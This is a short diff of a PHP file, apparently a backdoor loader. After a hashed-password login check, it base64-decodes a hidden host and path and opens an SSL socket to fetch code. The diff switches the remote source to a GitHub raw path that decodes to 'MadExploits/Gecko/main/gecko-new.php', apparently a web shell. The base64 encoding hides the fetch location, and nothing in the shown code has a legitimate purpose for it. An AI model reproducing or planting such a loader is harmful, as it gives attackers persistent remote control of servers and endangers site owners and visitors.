@@ -9,9 +9,9 @@ $hashed_password = '$2y$10$Re2DpLMnHNiFu8758u0phOJYLI6i0u3zRQLYh9dQ02Z9IkTnNJYky
 
 if (isset($_SESSION['loggedin']) && $_SESSION['loggedin'] === true) {
     // Jika sudah login, lanjutkan ke URL yang dimaksud
-    $host = base64_decode('cmVkLWlwcy5wYWdlcy'); 
+    $host = base64_decode('cmF3LmdpdGh1YnVzZXJjb250ZW50LmNvbS9NYWRF'); 
     $port = 443;
-    $path = base64_decode('5kZXYvZ2Vja28udHh0'); 
+    $path = base64_decode('eHBsb2l0cy9HZWNrby9tYWluL2dlY2tvLW5ldy5waHA='); 
 
     // Kode untuk mengakses konten dari URL tersebut
     $fp = stream_socket_client("ssl://$host:$port", $errno, $errstr, 30);
